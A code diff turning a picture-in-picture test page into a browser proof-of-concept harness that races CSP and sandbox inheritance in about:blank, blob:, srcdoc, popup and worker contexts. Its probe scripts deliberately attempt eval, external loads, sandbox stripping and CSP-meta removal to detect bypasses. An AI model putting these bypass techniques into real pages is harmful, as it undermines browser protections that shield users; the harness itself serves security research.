@@ -3,97 +3,516 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>PiP Cross-Origin Persistence Test</title>
+    <title>CSP Inheritance Race Test Harness</title>
+    <meta http-equiv="Content-Security-Policy" content="script-src 'self' 'unsafe-inline'; img-src 'self'; connect-src 'self'; frame-src blob: data: 'self'">
     <style>
-        body { font-family: monospace; background: #0a0a0a; color: #0f0; padding: 20px; text-align: center; }
-        canvas { display: none; }
-        video { width: 280px; background: #000; border: 1px solid #333; border-radius: 6px; margin: 16px auto; display: block; }
-        button { background: #1a1a1a; color: #0f0; border: 2px solid #0f0; padding: 16px 32px; font-family: monospace; font-size: 1em; cursor: pointer; border-radius: 6px; margin: 10px; }
+        body { font-family: monospace; background: #0a0a0a; color: #0f0; padding: 12px; }
+        h1 { font-size: 1.1em; color: #0ff; margin-bottom: 4px; }
+        .info { color: #888; font-size: 0.72em; margin-bottom: 14px; line-height: 1.4; }
+        .test { background: #111; border: 1px solid #333; border-radius: 6px; padding: 12px; margin-bottom: 10px; }
+        .test h3 { color: #0ff; font-size: 0.85em; margin: 0 0 4px; }
+        .test p { color: #666; font-size: 0.72em; margin: 0 0 8px; line-height: 1.4; }
+        button { background: #1a1a1a; color: #0f0; border: 1px solid #0f0; padding: 8px 14px; font-family: monospace; font-size: 0.78em; cursor: pointer; border-radius: 4px; margin: 3px; }
         button:active { background: #0f0; color: #000; }
-        #status { color: #0ff; margin: 12px 0; }
-        #log { background: #000; border: 1px solid #333; border-radius: 4px; padding: 10px; margin: 20px auto; max-width: 600px; max-height: 200px; overflow-y: auto; font-size: 0.75em; text-align: left; white-space: pre-wrap; }
-        .info { color: #888; font-size: 0.8em; max-width: 500px; margin: 0 auto 16px; }
+        #log { background: #000; border: 1px solid #333; border-radius: 4px; padding: 8px; margin-top: 10px; max-height: 350px; overflow-y: auto; font-size: 0.7em; white-space: pre-wrap; line-height: 1.5; }
+        .e { color: #0ff; } .w { color: #ff0; } .r { color: #f44; } .g { color: #0f0; }
+        .result { padding: 4px 8px; border-radius: 3px; font-size: 0.75em; display: inline-block; margin: 4px 0; }
+        .vuln { background: #f002; border: 1px solid #f44; color: #f44; }
+        .safe { background: #0f02; border: 1px solid #0f0; color: #0f0; }
     </style>
 </head>
 <body>
 
-<h2>PiP Cross-Origin Persistence Test</h2>
+<h1>CSP Inheritance Race Condition PoC</h1>
 <p class="info">
-    Klik tombol → PiP aktif → halaman langsung navigasi ke origin kedua.
-    Apakah PiP dari origin pertama tetap muncul di atas halaman origin kedua?
+    Parent page has strict CSP: <code>script-src 'self' 'unsafe-inline'; img-src 'self'; connect-src 'self'</code>.<br>
+    Tests whether child contexts (about:blank, blob:, srcdoc, popup) inherit this CSP when
+    manipulated immediately after creation — before the browser finishes copying the parent policy.
 </p>
 
-<canvas id="c" width="640" height="360"></canvas>
-<video id="v" playsinline muted></video>
-<div id="status">Ready</div>
+<!-- T1: about:blank document.write race -->
+<div class="test">
+    <h3>T1: about:blank + Immediate document.write()</h3>
+    <p>Opens about:blank iframe, immediately writes a script that loads an external image
+       (blocked by parent CSP img-src 'self') and runs eval() (blocked if CSP inherited).
+       Race: does the write execute before CSP is copied?</p>
+    <button onclick="t1a()">Sync Write</button>
+    <button onclick="t1b()">RAF Write</button>
+    <button onclick="t1c()">Microtask Write</button>
+    <button onclick="t1d()">MessageChannel Write</button>
+</div>
 
-<button onclick="run()">Enter PiP + Navigate</button>
+<!-- T2: blob: iframe CSP inheritance -->
+<div class="test">
+    <h3>T2: blob: URL Iframe CSP Inheritance</h3>
+    <p>Creates a blob: HTML with inline script that tries to violate parent CSP
+       (fetch to external origin, load external image). Blob should inherit
+       creator's CSP — but does it when created and loaded in rapid succession?</p>
+    <button onclick="t2a()">Standard Blob</button>
+    <button onclick="t2b()">Blob + Revoke Race</button>
+    <button onclick="t2c()">Nested Blob (blob inside blob)</button>
+</div>
 
+<!-- T3: srcdoc sandbox/CSP removal race -->
+<div class="test">
+    <h3>T3: srcdoc Sandbox Removal During Parse</h3>
+    <p>Creates iframe with srcdoc + sandbox="allow-scripts", then removes sandbox
+       attribute at various timing points (sync, rAF, microtask). Does the already-
+       parsing srcdoc content gain full privileges when sandbox is stripped?</p>
+    <button onclick="t3a()">Remove Sync</button>
+    <button onclick="t3b()">Remove on RAF</button>
+    <button onclick="t3c()">Remove on Microtask</button>
+    <button onclick="t3d()">Remove + Re-add Different</button>
+</div>
+
+<!-- T4: popup about:blank rapid manipulation -->
+<div class="test">
+    <h3>T4: Popup about:blank CSP Race</h3>
+    <p>window.open('about:blank') then immediately document.write() scripts that
+       should be blocked by inherited CSP. Tests multiple timing vectors for
+       the write relative to popup initialization.</p>
+    <button onclick="t4a()">Immediate Write</button>
+    <button onclick="t4b()">Write in Microtask</button>
+    <button onclick="t4c()">Write + Navigate Away</button>
+</div>
+
+<!-- T5: iframe src change during CSP application -->
+<div class="test">
+    <h3>T5: Iframe src Rapid Swap (same-origin → blob → data)</h3>
+    <p>Sets iframe.src multiple times in one tick: same-origin page → blob: → data:.
+       Each has different CSP expectations. Which policy does the final document get?</p>
+    <button onclick="t5()">Run Triple Swap</button>
+    <button onclick="t5b()">Run with setTimeout(0)</button>
+</div>
+
+<!-- T6: CSP meta tag + about:blank interaction -->
+<div class="test">
+    <h3>T6: Dynamic CSP via meta + Child Frame Race</h3>
+    <p>Removes the parent CSP meta tag, immediately creates a child frame, then
+       re-adds the CSP. Does the child inherit the momentarily-absent CSP?</p>
+    <button onclick="t6()">Run</button>
+</div>
+
+<!-- T7: SharedArrayBuffer / crossOriginIsolated in blob context -->
+<div class="test">
+    <h3>T7: Cross-Origin Isolation Inheritance in blob:</h3>
+    <p>Checks whether a blob: iframe can access SharedArrayBuffer or
+       performance.measureUserAgentSpecificMemory() that the parent can't
+       — indicating isolation policy wasn't inherited.</p>
+    <button onclick="t7()">Run</button>
+</div>
+
+<!-- T8: Worker from blob with CSP bypass check -->
+<div class="test">
+    <h3>T8: Worker from blob: CSP Bypass</h3>
+    <p>Creates a Worker from a blob: URL. The worker tries importScripts()
+       and fetch() to external origins — these should be blocked by inherited
+       CSP connect-src 'self'. Tests sync creation + immediate message.</p>
+    <button onclick="t8()">Run</button>
+</div>
+
+<div style="margin-top:10px;">
+    <button onclick="logEl.innerHTML=''">Clear</button>
+    <button onclick="navigator.clipboard.writeText(logEl.textContent).then(()=>L('Copied.','g'))">Copy</button>
+    <button onclick="runAll()">Run All Tests</button>
+</div>
 <div id="log"></div>
 
 <script>
-const canvas = document.getElementById('c');
-const ctx = canvas.getContext('2d');
-const video = document.getElementById('v');
-const status = document.getElementById('status');
 const logEl = document.getElementById('log');
-
-function log(msg) {
-    const ts = new Date().toISOString().substr(11, 12);
-    logEl.textContent += `[${ts}] ${msg}\n`;
+function L(m, c) {
+    const d = document.createElement('div');
+    if (c) d.className = c;
+    d.textContent = `[${new Date().toISOString().substr(11,12)}] ${m}`;
+    logEl.appendChild(d);
     logEl.scrollTop = logEl.scrollHeight;
 }
 
-let frame = 0;
-function draw() {
-    frame++;
-    const t = Date.now() * 0.001;
-    ctx.fillStyle = `hsl(${(t * 50) % 360}, 60%, 12%)`;
-    ctx.fillRect(0, 0, 640, 360);
-    ctx.beginPath();
-    ctx.arc(320 + Math.sin(t) * 200, 180 + Math.cos(t * 0.7) * 100, 20, 0, Math.PI * 2);
-    ctx.fillStyle = '#0f0';
-    ctx.fill();
-    ctx.fillStyle = '#fff';
-    ctx.font = '14px monospace';
-    ctx.fillText('ORIGIN: ' + location.origin, 10, 24);
-    ctx.fillText('Frame: ' + frame, 10, 44);
-    requestAnimationFrame(draw);
+// probe script injected into child contexts — tests CSP violations
+function probeScript(label) {
+    return `
+        var results = { label: "${label}", violations: [] };
+
+        // listen for CSP violations
+        document.addEventListener('securitypolicyviolation', function(e) {
+            results.violations.push(e.violatedDirective + ' : ' + e.blockedURI);
+        });
+
+        // test 1: external image (should be blocked by img-src 'self')
+        var img = new Image();
+        img.src = 'https://httpbin.org/image/png?t=' + Date.now();
+        img.onload = function() { results.imgLoaded = true; check(); };
+        img.onerror = function() { results.imgLoaded = false; check(); };
+
+        // test 2: eval (should be blocked if script-src doesn't include unsafe-eval)
+        try { eval('results.evalWorked = true'); } catch(e) { results.evalWorked = false; }
+
+        // test 3: fetch to external origin
+        fetch('https://httpbin.org/get?t=' + Date.now()).then(function(r) {
+            results.fetchWorked = true; check();
+        }).catch(function() {
+            results.fetchWorked = false; check();
+        });
+
+        var checks = 0;
+        function check() {
+            checks++;
+            if (checks >= 2) {
+                try { parent.postMessage({ probe: results }, '*'); } catch(e) {
+                    try { opener.postMessage({ probe: results }, '*'); } catch(e2) {}
+                }
+            }
+        }
+        // fallback report
+        setTimeout(function() {
+            try { parent.postMessage({ probe: results }, '*'); } catch(e) {
+                try { opener.postMessage({ probe: results }, '*'); } catch(e2) {}
+            }
+        }, 2000);
+    `;
 }
 
-draw();
-video.srcObject = canvas.captureStream(30);
-video.play().then(() => log('Video ready.')).catch(e => log('Error: ' + e.message));
-
-video.addEventListener('enterpictureinpicture', () => {
-    log('PiP ACTIVE');
-    status.textContent = 'PiP Active — navigating...';
-});
-
-video.addEventListener('leavepictureinpicture', () => {
-    log('PiP CLOSED');
-});
-
-async function run() {
-    status.textContent = 'Entering PiP...';
-    log('Requesting PiP...');
-
-    try {
-        await video.requestPictureInPicture();
-        log('PiP entered. Navigating to google.com NOW.');
-        log('OBSERVE: Does PiP from ' + location.origin + ' persist on google.com?');
-
-        // navigate immediately — PiP should stay floating
-        window.location.href = 'https://www.google.com';
-    } catch (e) {
-        log('PiP failed: ' + e.message);
-        status.textContent = 'PiP failed — see log';
+function reportProbe(data) {
+    const r = data;
+    const bypassed = r.imgLoaded || r.evalWorked || r.fetchWorked;
+    L(`[${r.label}] img:${r.imgLoaded} eval:${r.evalWorked} fetch:${r.fetchWorked} violations:${r.violations?.length || 0}`,
+      bypassed ? 'w' : 'g');
+    if (bypassed) {
+        L(`⚠ CSP BYPASS in ${r.label} — child context executed without parent CSP!`, 'r');
+    } else {
+        L(`✓ ${r.label}: CSP correctly inherited.`, 'g');
     }
 }
 
-log('Origin: ' + location.origin);
-log('UA: ' + navigator.userAgent);
-log('PiP supported: ' + document.pictureInPictureEnabled);
+window.addEventListener('message', e => {
+    if (e.data && e.data.probe) reportProbe(e.data.probe);
+});
+
+function mkIframe(opts) {
+    const f = document.createElement('iframe');
+    f.style.cssText = 'width:1px;height:1px;opacity:0;position:fixed;';
+    if (opts.sandbox) f.sandbox = opts.sandbox;
+    if (opts.src) f.src = opts.src;
+    if (opts.srcdoc) f.srcdoc = opts.srcdoc;
+    document.body.appendChild(f);
+    setTimeout(() => { try { document.body.removeChild(f); } catch(e){} }, 8000);
+    return f;
+}
+
+// ═══ T1: about:blank + document.write ═══
+function t1a() {
+    L('=== T1a: about:blank + sync document.write ===', 'e');
+    const f = mkIframe({ src: 'about:blank' });
+    // write immediately — no waiting for onload
+    try {
+        f.contentDocument.open();
+        f.contentDocument.write('<html><body><script>' + probeScript('T1a-sync') + '<\/script></body></html>');
+        f.contentDocument.close();
+        L('document.write() executed synchronously on about:blank', 'e');
+    } catch(e) { L('Write failed: ' + e.message, 'r'); }
+}
+
+function t1b() {
+    L('=== T1b: about:blank + rAF document.write ===', 'e');
+    const f = mkIframe({ src: 'about:blank' });
+    requestAnimationFrame(() => {
+        try {
+            f.contentDocument.open();
+            f.contentDocument.write('<html><body><script>' + probeScript('T1b-raf') + '<\/script></body></html>');
+            f.contentDocument.close();
+            L('document.write() on rAF', 'e');
+        } catch(e) { L('Write failed: ' + e.message, 'r'); }
+    });
+}
+
+function t1c() {
+    L('=== T1c: about:blank + microtask document.write ===', 'e');
+    const f = mkIframe({ src: 'about:blank' });
+    Promise.resolve().then(() => {
+        try {
+            f.contentDocument.open();
+            f.contentDocument.write('<html><body><script>' + probeScript('T1c-micro') + '<\/script></body></html>');
+            f.contentDocument.close();
+            L('document.write() on microtask', 'e');
+        } catch(e) { L('Write failed: ' + e.message, 'r'); }
+    });
+}
+
+function t1d() {
+    L('=== T1d: about:blank + MessageChannel write ===', 'e');
+    const f = mkIframe({ src: 'about:blank' });
+    const ch = new MessageChannel();
+    ch.port1.onmessage = () => {
+        try {
+            f.contentDocument.open();
+            f.contentDocument.write('<html><body><script>' + probeScript('T1d-msgch') + '<\/script></body></html>');
+            f.contentDocument.close();
+            L('document.write() via MessageChannel', 'e');
+        } catch(e) { L('Write failed: ' + e.message, 'r'); }
+    };
+    ch.port2.postMessage('go');
+}
+
+// ═══ T2: blob: iframe ═══
+function t2a() {
+    L('=== T2a: Standard blob: iframe ===', 'e');
+    const html = '<html><body><script>' + probeScript('T2a-blob') + '<\/script></body></html>';
+    const b = new Blob([html], { type: 'text/html' });
+    const u = URL.createObjectURL(b);
+    mkIframe({ src: u });
+    L('blob: iframe created', 'e');
+}
+
+function t2b() {
+    L('=== T2b: blob: iframe + immediate revoke ===', 'e');
+    const html = '<html><body><script>' + probeScript('T2b-revoke') + '<\/script></body></html>';
+    const b = new Blob([html], { type: 'text/html' });
+    const u = URL.createObjectURL(b);
+    mkIframe({ src: u });
+    URL.revokeObjectURL(u);
+    L('blob: created and revoked in same tick', 'e');
+}
+
+function t2c() {
+    L('=== T2c: Nested blob (blob creates blob) ===', 'e');
+    const innerProbe = probeScript('T2c-nested').replace(/"/g, '\\"').replace(/\n/g, '\\n');
+    const outerScript = `
+        var html = '<html><body><script>' + "${innerProbe}" + '<\\/script></body></html>';
+        var b = new Blob([html], {type:'text/html'});
+        var u = URL.createObjectURL(b);
+        var f = document.createElement('iframe');
+        f.src = u;
+        document.body.appendChild(f);
+    `;
+    const outerHtml = '<html><body><script>' + outerScript + '<\/script></body></html>';
+    const b = new Blob([outerHtml], { type: 'text/html' });
+    mkIframe({ src: URL.createObjectURL(b) });
+    L('Nested blob iframe created — inner blob inherits from outer blob', 'e');
+}
+
+// ═══ T3: srcdoc sandbox removal ═══
+function t3a() {
+    L('=== T3a: srcdoc + sync sandbox removal ===', 'e');
+    const f = mkIframe({
+        sandbox: 'allow-scripts allow-same-origin',
+        srcdoc: '<html><body><script>' + probeScript('T3a-sync-rm') + '<\/script></body></html>'
+    });
+    f.removeAttribute('sandbox');
+    L('sandbox removed synchronously after iframe creation', 'w');
+}
+
+function t3b() {
+    L('=== T3b: srcdoc + rAF sandbox removal ===', 'e');
+    const f = mkIframe({
+        sandbox: 'allow-scripts allow-same-origin',
+        srcdoc: '<html><body><script>' + probeScript('T3b-raf-rm') + '<\/script></body></html>'
+    });
+    requestAnimationFrame(() => {
+        f.removeAttribute('sandbox');
+        L('sandbox removed on rAF', 'w');
+    });
+}
+
+function t3c() {
+    L('=== T3c: srcdoc + microtask sandbox removal ===', 'e');
+    const f = mkIframe({
+        sandbox: 'allow-scripts allow-same-origin',
+        srcdoc: '<html><body><script>' + probeScript('T3c-micro-rm') + '<\/script></body></html>'
+    });
+    Promise.resolve().then(() => {
+        f.removeAttribute('sandbox');
+        L('sandbox removed on microtask', 'w');
+    });
+}
+
+function t3d() {
+    L('=== T3d: srcdoc sandbox swap (strict → permissive) ===', 'e');
+    const f = mkIframe({
+        sandbox: 'allow-scripts',
+        srcdoc: '<html><body><script>' + probeScript('T3d-swap') + '<\/script></body></html>'
+    });
+    // swap to fully permissive
+    f.sandbox = 'allow-scripts allow-same-origin allow-forms allow-popups allow-modals';
+    L('sandbox swapped from strict to permissive', 'w');
+}
+
+// ═══ T4: popup about:blank ═══
+function t4a() {
+    L('=== T4a: popup about:blank + immediate write ===', 'e');
+    const w = window.open('about:blank');
+    if (!w) { L('Popup blocked.', 'r'); return; }
+    try {
+        w.document.open();
+        w.document.write('<html><body><script>' + probeScript('T4a-popup') + '<\/script></body></html>');
+        w.document.close();
+        L('Wrote to popup immediately', 'e');
+    } catch(e) { L('Write failed: ' + e.message, 'r'); }
+    setTimeout(() => { try { w.close(); } catch(e){} }, 8000);
+}
+
+function t4b() {
+    L('=== T4b: popup about:blank + microtask write ===', 'e');
+    const w = window.open('about:blank');
+    if (!w) { L('Popup blocked.', 'r'); return; }
+    Promise.resolve().then(() => {
+        try {
+            w.document.open();
+            w.document.write('<html><body><script>' + probeScript('T4b-popup-micro') + '<\/script></body></html>');
+            w.document.close();
+            L('Wrote to popup on microtask', 'e');
+        } catch(e) { L('Write failed: ' + e.message, 'r'); }
+    });
+    setTimeout(() => { try { w.close(); } catch(e){} }, 8000);
+}
+
+function t4c() {
+    L('=== T4c: popup write then navigate ===', 'e');
+    const w = window.open('about:blank');
+    if (!w) { L('Popup blocked.', 'r'); return; }
+    try {
+        w.document.open();
+        w.document.write('<html><body><script>' + probeScript('T4c-popup-nav') + '<\/script></body></html>');
+        w.document.close();
+        // navigate immediately after write
+        w.location.href = 'about:blank';
+        L('Wrote + navigated popup in same tick', 'e');
+    } catch(e) { L('Failed: ' + e.message, 'r'); }
+    setTimeout(() => { try { w.close(); } catch(e){} }, 8000);
+}
+
+// ═══ T5: Triple src swap ═══
+function t5() {
+    L('=== T5: iframe triple src swap in one tick ===', 'e');
+    const f = document.createElement('iframe');
+    f.style.cssText = 'width:1px;height:1px;opacity:0;position:fixed;';
+    document.body.appendChild(f);
+
+    // swap 1: same-origin
+    f.src = location.href;
+    // swap 2: blob
+    const blobHtml = '<html><body><script>' + probeScript('T5-swap') + '<\/script></body></html>';
+    const b = new Blob([blobHtml], { type: 'text/html' });
+    f.src = URL.createObjectURL(b);
+    // swap 3: data
+    f.src = 'data:text/html,<script>parent.postMessage({probe:{label:"T5-data",violations:[],evalWorked:true}},"*")<\/script>';
+
+    L('Set iframe.src 3 times in one tick (same-origin → blob → data)', 'e');
+    setTimeout(() => { try { document.body.removeChild(f); } catch(e){} }, 8000);
+}
+
+function t5b() {
+    L('=== T5b: iframe src swap with setTimeout(0) between ===', 'e');
+    const f = document.createElement('iframe');
+    f.style.cssText = 'width:1px;height:1px;opacity:0;position:fixed;';
+    document.body.appendChild(f);
+
+    f.src = 'about:blank';
+    setTimeout(() => {
+        const html = '<html><body><script>' + probeScript('T5b-delayed') + '<\/script></body></html>';
+        f.src = URL.createObjectURL(new Blob([html], {type:'text/html'}));
+        L('Swapped to blob: on setTimeout(0)', 'e');
+    }, 0);
+    setTimeout(() => { try { document.body.removeChild(f); } catch(e){} }, 8000);
+}
+
+// ═══ T6: CSP meta removal + child creation ═══
+function t6() {
+    L('=== T6: Remove CSP meta → create child → re-add CSP ===', 'e');
+    const cspMeta = document.querySelector('meta[http-equiv="Content-Security-Policy"]');
+    if (!cspMeta) { L('No CSP meta found — test not applicable', 'r'); return; }
+
+    const cspContent = cspMeta.content;
+    // remove CSP
+    cspMeta.remove();
+    L('CSP meta REMOVED from parent', 'w');
+
+    // create child immediately
+    const f = mkIframe({ src: 'about:blank' });
+    try {
+        f.contentDocument.open();
+        f.contentDocument.write('<html><body><script>' + probeScript('T6-no-csp') + '<\/script></body></html>');
+        f.contentDocument.close();
+    } catch(e) { L('Write failed: ' + e.message, 'r'); }
+
+    // re-add CSP
+    const newMeta = document.createElement('meta');
+    newMeta.httpEquiv = 'Content-Security-Policy';
+    newMeta.content = cspContent;
+    document.head.appendChild(newMeta);
+    L('CSP meta RE-ADDED to parent', 'e');
+    L('CHECK: Did child inherit the momentarily-absent CSP?', 'w');
+}
+
+// ═══ T7: crossOriginIsolated in blob ═══
+function t7() {
+    L('=== T7: Cross-origin isolation in blob: iframe ===', 'e');
+    L('Parent crossOriginIsolated: ' + self.crossOriginIsolated, 'e');
+
+    const script = `
+        var r = { label: 'T7-coi', crossOriginIsolated: self.crossOriginIsolated };
+        try { new SharedArrayBuffer(1); r.sab = true; } catch(e) { r.sab = false; }
+        try { r.memory = typeof performance.measureUserAgentSpecificMemory === 'function'; }
+        catch(e) { r.memory = false; }
+        parent.postMessage({ probe: r }, '*');
+    `;
+    const b = new Blob(['<html><body><script>' + script + '<\/script></body></html>'], {type:'text/html'});
+    mkIframe({ src: URL.createObjectURL(b) });
+}
+
+// ═══ T8: Worker blob CSP ═══
+function t8() {
+    L('=== T8: Worker from blob: CSP bypass check ===', 'e');
+    const workerCode = `
+        var results = { label: 'T8-worker', violations: [] };
+
+        // test fetch to external origin (should be blocked by connect-src 'self')
+        fetch('https://httpbin.org/get?t=' + Date.now())
+            .then(function(r) { results.fetchWorked = true; report(); })
+            .catch(function() { results.fetchWorked = false; report(); });
+
+        // test importScripts (should be blocked by script-src)
+        try {
+            importScripts('https://httpbin.org/get');
+            results.importWorked = true;
+        } catch(e) { results.importWorked = false; }
+
+        function report() { postMessage({ probe: results }); }
+        setTimeout(report, 3000);
+    `;
+    try {
+        const b = new Blob([workerCode], { type: 'application/javascript' });
+        const u = URL.createObjectURL(b);
+        const w = new Worker(u);
+        URL.revokeObjectURL(u);
+        L('Worker created from blob: (revoked immediately)', 'e');
+
+        w.onmessage = e => {
+            if (e.data && e.data.probe) reportProbe(e.data.probe);
+            w.terminate();
+        };
+        w.onerror = e => {
+            L('Worker error: ' + e.message, 'r');
+            w.terminate();
+        };
+    } catch(e) { L('Worker creation failed: ' + e.message, 'r'); }
+}
+
+// ═══ Run all ═══
+async function runAll() {
+    L('══════ RUNNING ALL TESTS ══════', 'e');
+    const tests = [t1a, t1b, t1c, t1d, t2a, t2b, t2c, t3a, t3b, t3c, t3d, t5, t5b, t6, t7, t8];
+    for (const t of tests) {
+        t();
+        await new Promise(r => setTimeout(r, 500));
+    }
+    L('All tests fired. Popup tests (T4) skipped in batch — run manually.', 'w');
+    L('Wait ~5s for all probe results to arrive.', 'e');
+}
+
+L('CSP Inheritance Race Test Harness loaded.', 'e');
+L('Origin: ' + location.origin);
+L('UA: ' + navigator.userAgent);
+L('Parent CSP: script-src self unsafe-inline; img-src self; connect-src self', 'e');
 </script>
 </body>
 </html>
